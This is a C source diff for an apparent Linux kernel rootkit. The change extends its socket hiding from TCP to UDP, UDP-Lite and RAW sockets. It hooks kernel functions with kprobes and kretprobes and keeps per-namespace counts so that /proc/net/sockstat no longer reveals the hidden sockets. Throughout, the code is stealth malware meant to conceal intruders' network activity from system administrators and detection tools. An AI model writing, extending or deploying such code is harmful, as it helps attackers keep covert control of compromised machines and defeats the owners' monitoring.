@@ -189,6 +189,8 @@ static notrace bool should_hide_sock(struct sock *sk)
     init_cached_ip();
     
     sport = ntohs(inet->inet_sport);
+    if (!sport && sk->sk_type == SOCK_DGRAM && inet->inet_num)
+        sport = inet->inet_num;   /* udp_lib_get_port sets inet_num first */
     dport = ntohs(inet->inet_dport);
     
     /* v8.5: port-only match hid EVERY 443 socket on the host — mass-hiding
@@ -977,58 +979,91 @@ static notrace int hooked_ctnetlink_dump_table(struct sk_buff *skb,
  * netns's /proc/net/sockstat. */
 #define NCH_TRACKED_SOCK_MAX 1024
 #define NCH_NET_COUNT_MAX 256
+#define NCH_SK_PROTO_TCP      0
+#define NCH_SK_PROTO_UDP      1
+#define NCH_SK_PROTO_UDPLITE  2
+#define NCH_SK_PROTO_RAW      3
+#define NCH_SK_PROTO_NUM      4
 struct nch_net_count {
     struct net *net;
-    atomic_t v4;
-    atomic_t v6;
+    atomic_t v4[NCH_SK_PROTO_NUM];
+    atomic_t v6[NCH_SK_PROTO_NUM];
 };
-static struct sock *nch_tracked_socks[NCH_TRACKED_SOCK_MAX];
+struct nch_tracked_sock {
+    struct sock *sk;
+    u8 proto;
+};
+static struct nch_tracked_sock nch_tracked_socks[NCH_TRACKED_SOCK_MAX];
 static int nch_tracked_sock_nr;
 static struct nch_net_count nch_net_counts[NCH_NET_COUNT_MAX];
 static DEFINE_SPINLOCK(nch_net_count_lock);
 
 /* Caller holds nch_net_count_lock. */
 static notrace void nch_net_count_add_locked(struct net *net, int family,
-                                             int delta)
+                                             int proto, int delta)
 {
     int i, free_slot = -1;
 
-    if (!net)
+    if (!net || proto < 0 || proto >= NCH_SK_PROTO_NUM)
         return;
     for (i = 0; i < NCH_NET_COUNT_MAX; i++) {
         if (nch_net_counts[i].net == net) {
             if (family == AF_INET)
-                atomic_add(delta, &nch_net_counts[i].v4);
+                atomic_add(delta, &nch_net_counts[i].v4[proto]);
             else if (family == AF_INET6)
-                atomic_add(delta, &nch_net_counts[i].v6);
+                atomic_add(delta, &nch_net_counts[i].v6[proto]);
             return;
         }
         if (!nch_net_counts[i].net && free_slot < 0)
             free_slot = i;
     }
+    if (free_slot < 0 && delta > 0) {
+        /* Reuse a zero-count slot from a netns that no longer has any
+         * tracked hidden sockets instead of leaking the 256-slot table. */
+        for (i = 0; i < NCH_NET_COUNT_MAX; i++) {
+            int j;
+            bool zero = true;
+
+            if (!nch_net_counts[i].net)
+                continue;
+            for (j = 0; j < NCH_SK_PROTO_NUM; j++) {
+                if (atomic_read(&nch_net_counts[i].v4[j]) != 0 ||
+                    atomic_read(&nch_net_counts[i].v6[j]) != 0) {
+                    zero = false;
+                    break;
+                }
+            }
+            if (zero) {
+                free_slot = i;
+                break;
+            }
+        }
+    }
     if (free_slot >= 0 && delta > 0) {
         nch_net_counts[free_slot].net = net;
-        atomic_set(&nch_net_counts[free_slot].v4, 0);
-        atomic_set(&nch_net_counts[free_slot].v6, 0);
+        for (i = 0; i < NCH_SK_PROTO_NUM; i++) {
+            atomic_set(&nch_net_counts[free_slot].v4[i], 0);
+            atomic_set(&nch_net_counts[free_slot].v6[i], 0);
+        }
         if (family == AF_INET)
-            atomic_set(&nch_net_counts[free_slot].v4, delta);
+            atomic_set(&nch_net_counts[free_slot].v4[proto], delta);
         else if (family == AF_INET6)
-            atomic_set(&nch_net_counts[free_slot].v6, delta);
+            atomic_set(&nch_net_counts[free_slot].v6[proto], delta);
     }
 }
 
-static notrace int nch_net_count_get(struct net *net, bool v6)
+static notrace int nch_net_count_get(struct net *net, bool v6, int proto)
 {
     unsigned long flags;
     int i, val = 0;
 
-    if (!net)
+    if (!net || proto < 0 || proto >= NCH_SK_PROTO_NUM)
         return 0;
     spin_lock_irqsave(&nch_net_count_lock, flags);
     for (i = 0; i < NCH_NET_COUNT_MAX; i++) {
         if (nch_net_counts[i].net == net) {
-            val = atomic_read(v6 ? &nch_net_counts[i].v6
-                                 : &nch_net_counts[i].v4);
+            val = atomic_read(v6 ? &nch_net_counts[i].v6[proto]
+                                 : &nch_net_counts[i].v4[proto]);
             break;
         }
     }
@@ -1036,19 +1071,88 @@ static notrace int nch_net_count_get(struct net *net, bool v6)
     return val < 0 ? 0 : val;
 }
 
-notrace int nch_hidden_tcp_sock_count(void)
+ static notrace int nch_hidden_sock_count(bool v6, int proto)
 {
     struct net *net = current->nsproxy ? current->nsproxy->net_ns : NULL;
-    return nch_net_count_get(net, false);
+    return nch_net_count_get(net, v6, proto);
+}
+
+static notrace bool nch_current_task_hidden(void);
+
+notrace int nch_hidden_tcp_sock_count(void)
+{
+    return nch_hidden_sock_count(false, NCH_SK_PROTO_TCP);
 }
 
 notrace int nch_hidden_tcp6_sock_count(void)
 {
-    struct net *net = current->nsproxy ? current->nsproxy->net_ns : NULL;
-    return nch_net_count_get(net, true);
+    return nch_hidden_sock_count(true, NCH_SK_PROTO_TCP);
+}
+
+notrace int nch_hidden_udp_sock_count(void)
+{
+    return nch_hidden_sock_count(false, NCH_SK_PROTO_UDP);
+}
+
+notrace int nch_hidden_udp6_sock_count(void)
+{
+    return nch_hidden_sock_count(true, NCH_SK_PROTO_UDP);
+}
+
+notrace int nch_hidden_udplite_sock_count(void)
+{
+    return nch_hidden_sock_count(false, NCH_SK_PROTO_UDPLITE);
+}
+
+notrace int nch_hidden_udplite6_sock_count(void)
+{
+    return nch_hidden_sock_count(true, NCH_SK_PROTO_UDPLITE);
+}
+
+notrace int nch_hidden_raw_sock_count(void)
+{
+    return nch_hidden_sock_count(false, NCH_SK_PROTO_RAW);
+}
+
+notrace int nch_hidden_raw6_sock_count(void)
+{
+    return nch_hidden_sock_count(true, NCH_SK_PROTO_RAW);
+}
+
+notrace void nch_hidden_sock_acquire(struct sock *sk, u8 proto)
+{
+    unsigned long flags;
+    int i;
+
+    if (!sk || (sk->sk_family != AF_INET && sk->sk_family != AF_INET6))
+        return;
+    if (proto >= NCH_SK_PROTO_NUM)
+        return;
+    spin_lock_irqsave(&nch_net_count_lock, flags);
+    for (i = 0; i < nch_tracked_sock_nr; i++) {
+        if (nch_tracked_socks[i].sk == sk) {
+            spin_unlock_irqrestore(&nch_net_count_lock, flags);
+            return;
+        }
+    }
+    if (nch_tracked_sock_nr < NCH_TRACKED_SOCK_MAX) {
+        nch_tracked_socks[nch_tracked_sock_nr].sk = sk;
+        nch_tracked_socks[nch_tracked_sock_nr].proto = proto;
+        nch_tracked_sock_nr++;
+        nch_net_count_add_locked(sock_net(sk), sk->sk_family, proto, 1);
+    } else {
+        pr_warn_ratelimited("[net] hidden socket tracker full (%d); sockstat count degraded\n",
+                            NCH_TRACKED_SOCK_MAX);
+    }
+    spin_unlock_irqrestore(&nch_net_count_lock, flags);
 }
 
 notrace void nch_hidden_tcp_sock_acquire(struct sock *sk)
+{
+    nch_hidden_sock_acquire(sk, NCH_SK_PROTO_TCP);
+}
+
+notrace void nch_hidden_sock_release(struct sock *sk)
 {
     unsigned long flags;
     int i;
@@ -1057,39 +1161,190 @@ notrace void nch_hidden_tcp_sock_acquire(struct sock *sk)
         return;
     spin_lock_irqsave(&nch_net_count_lock, flags);
     for (i = 0; i < nch_tracked_sock_nr; i++) {
-        if (nch_tracked_socks[i] == sk) {
-            spin_unlock_irqrestore(&nch_net_count_lock, flags);
-            return;
+        if (nch_tracked_socks[i].sk == sk) {
+            u8 proto = nch_tracked_socks[i].proto;
+
+            nch_tracked_socks[i] = nch_tracked_socks[--nch_tracked_sock_nr];
+            nch_tracked_socks[nch_tracked_sock_nr].sk = NULL;
+            nch_tracked_socks[nch_tracked_sock_nr].proto = 0;
+            nch_net_count_add_locked(sock_net(sk), sk->sk_family, proto, -1);
+            break;
         }
-    }
-    if (nch_tracked_sock_nr < NCH_TRACKED_SOCK_MAX) {
-        nch_tracked_socks[nch_tracked_sock_nr++] = sk;
-        nch_net_count_add_locked(sock_net(sk), sk->sk_family, 1);
-    } else {
-        pr_warn_ratelimited("[net] hidden TCP tracker full (%d); sockstat count degraded\n",
-                            NCH_TRACKED_SOCK_MAX);
     }
     spin_unlock_irqrestore(&nch_net_count_lock, flags);
 }
 
 notrace void nch_hidden_tcp_sock_release(struct sock *sk)
 {
-    unsigned long flags;
-    int i;
-
-    if (!sk || (sk->sk_family != AF_INET && sk->sk_family != AF_INET6))
-        return;
-    spin_lock_irqsave(&nch_net_count_lock, flags);
-    for (i = 0; i < nch_tracked_sock_nr; i++) {
-        if (nch_tracked_socks[i] == sk) {
-            nch_tracked_socks[i] = nch_tracked_socks[--nch_tracked_sock_nr];
-            nch_tracked_socks[nch_tracked_sock_nr] = NULL;
-            nch_net_count_add_locked(sock_net(sk), sk->sk_family, -1);
-            break;
-        }
-    }
-    spin_unlock_irqrestore(&nch_net_count_lock, flags);
+    nch_hidden_sock_release(sk);
 }
+
+/* UDP/RAW sockstat accounting. udp_lib_get_port/raw_hash_sk run at bind
+ * time and udp_lib_unhash/raw_unhash_sk at close; direct kprobes work on
+ * every tier and avoid the udp_lib_get_port signature drift (3.10/4.4
+ * carry a compare callback argument that 5.4+ removed). */
+struct nch_udp_port_data {
+    struct sock *sk;
+};
+static struct kretprobe nch_udp_get_port_rp;
+static struct kprobe nch_udp_unhash_kp;
+static struct kretprobe nch_raw_hash_rp;
+static struct kprobe nch_raw_unhash_kp;
+static bool nch_udp_get_port_on, nch_udp_unhash_on;
+static bool nch_raw_hash_on, nch_raw_unhash_on;
+
+static notrace int nch_udp_get_port_entry(struct kretprobe_instance *ri,
+                                          struct pt_regs *regs)
+{
+    struct nch_udp_port_data *d = (struct nch_udp_port_data *)ri->data;
+
+    d->sk = (struct sock *)regs->di;
+    return 0;
+}
+
+static notrace int nch_udp_get_port_ret(struct kretprobe_instance *ri,
+                                        struct pt_regs *regs)
+{
+    struct nch_udp_port_data *d = (struct nch_udp_port_data *)ri->data;
+    struct sock *sk = d->sk;
+
+    if ((long)regs->ax != 0 || !sk)
+        return 0;
+    if (should_hide_sock(sk)) {
+        u8 proto = (sk->sk_protocol == IPPROTO_UDPLITE)
+                   ? NCH_SK_PROTO_UDPLITE : NCH_SK_PROTO_UDP;
+        nch_hidden_sock_acquire(sk, proto);
+    }
+    return 0;
+}
+
+static notrace int nch_udp_unhash_pre(struct kprobe *p, struct pt_regs *regs)
+{
+    struct sock *sk = (struct sock *)regs->di;
+
+    (void)p;
+    if (sk)
+        nch_hidden_sock_release(sk);
+    return 0;
+}
+
+static notrace int nch_raw_hash_entry(struct kretprobe_instance *ri,
+                                      struct pt_regs *regs)
+{
+    struct nch_udp_port_data *d = (struct nch_udp_port_data *)ri->data;
+
+    d->sk = (struct sock *)regs->di;
+    return 0;
+}
+
+static notrace int nch_raw_hash_ret(struct kretprobe_instance *ri,
+                                    struct pt_regs *regs)
+{
+    struct nch_udp_port_data *d = (struct nch_udp_port_data *)ri->data;
+    struct sock *sk = d->sk;
+
+    if (!sk)
+        return 0;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,0,0)
+    /* raw_hash_sk returned void on 3.10/4.4 and became int later. */
+    if ((long)regs->ax != 0)
+        return 0;
+#endif
+    /* raw_seq_show drops a raw row by hidden inode (packet_sock_hidden),
+     * not by should_hide_sock's address/port topology. A raw socket is
+     * hashed at socket() time, so record it here when the creating task is
+     * already hidden; visible raw sockets stay in the RAW: inuse count. */
+    if (nch_current_task_hidden())
+        nch_hidden_sock_acquire(sk, NCH_SK_PROTO_RAW);
+    return 0;
+}
+
+static notrace int nch_raw_unhash_pre(struct kprobe *p, struct pt_regs *regs)
+{
+    struct sock *sk = (struct sock *)regs->di;
+
+    (void)p;
+    if (sk)
+        nch_hidden_sock_release(sk);
+    return 0;
+}
+
+static void notrace nch_sockstat_kp_post(struct kprobe *p, struct pt_regs *regs,
+                                         unsigned long flags)
+{
+    (void)p; (void)regs; (void)flags;
+}
+
+static void nch_sockstat_kret_install(struct kretprobe *rp, const char *sym,
+                                      kretprobe_handler_t entry,
+                                      kretprobe_handler_t ret,
+                                      bool *on)
+{
+    unsigned long addr = (unsigned long)resolve_sym(sym);
+
+    if (!addr)
+        return;
+    memset(rp, 0, sizeof(*rp));
+    rp->kp.addr = (kprobe_opcode_t *)addr;
+    rp->entry_handler = entry;
+    rp->handler = ret;
+    rp->data_size = sizeof(struct nch_udp_port_data);
+    rp->maxactive = 256;
+    sd_protect_addr_named(addr, sym);
+    if (register_kretprobe(rp) == 0)
+        *on = true;
+}
+
+static void nch_sockstat_kp_install(struct kprobe *kp, const char *sym,
+                                    kprobe_pre_handler_t pre, bool *on)
+{
+    unsigned long addr = (unsigned long)resolve_sym(sym);
+
+    if (!addr)
+        return;
+    memset(kp, 0, sizeof(*kp));
+    kp->addr = (kprobe_opcode_t *)addr;
+    kp->pre_handler = pre;
+    kp->post_handler = nch_sockstat_kp_post;
+    sd_protect_addr_named(addr, sym);
+    if (register_kprobe(kp) == 0)
+        *on = true;
+}
+
+static void nch_sockstat_hooks_install(void)
+{
+    nch_sockstat_kret_install(&nch_udp_get_port_rp, "udp_lib_get_port",
+                              nch_udp_get_port_entry, nch_udp_get_port_ret,
+                              &nch_udp_get_port_on);
+    nch_sockstat_kp_install(&nch_udp_unhash_kp, "udp_lib_unhash",
+                            nch_udp_unhash_pre, &nch_udp_unhash_on);
+    nch_sockstat_kret_install(&nch_raw_hash_rp, "raw_hash_sk",
+                              nch_raw_hash_entry, nch_raw_hash_ret,
+                              &nch_raw_hash_on);
+    nch_sockstat_kp_install(&nch_raw_unhash_kp, "raw_unhash_sk",
+                            nch_raw_unhash_pre, &nch_raw_unhash_on);
+}
+
+static void nch_sockstat_hooks_remove(void)
+{
+    if (nch_udp_get_port_on) {
+        unregister_kretprobe(&nch_udp_get_port_rp);
+        nch_udp_get_port_on = false;
+    }
+    if (nch_udp_unhash_on) {
+        unregister_kprobe(&nch_udp_unhash_kp);
+        nch_udp_unhash_on = false;
+    }
+    if (nch_raw_hash_on) {
+        unregister_kretprobe(&nch_raw_hash_rp);
+        nch_raw_hash_on = false;
+    }
+    if (nch_raw_unhash_on) {
+        unregister_kprobe(&nch_raw_unhash_kp);
+        nch_raw_unhash_on = false;
+    }
+}
+
 /* ftrace-tier hooks receive the traced function's own calling convention
  * (the thunk redirects IP at function entry), NOT a pt_regs pointer:
  * int __inet_hash(struct sock *sk, struct sock *osk) and
@@ -2180,6 +2435,7 @@ notrace int hiding_tcp_init(void)
      * ctnetlink_dump_table, 6.4+ lacks tcp4_seq_show). Partial install is
      * fine — the rest of the toolkit must still come up. */
     fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
+    nch_sockstat_hooks_install();
 #if LINUX_VERSION_CODE < KERNEL_VERSION(5,0,0)
     nch_seed_hidden_listeners();
 #endif
@@ -2252,5 +2508,6 @@ notrace void hiding_tcp_exit(void)
         unregister_kprobe(&nch_nl_uni_kp);
         nch_nl_uni_on = false;
     }
+    nch_sockstat_hooks_remove();
     fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
 }
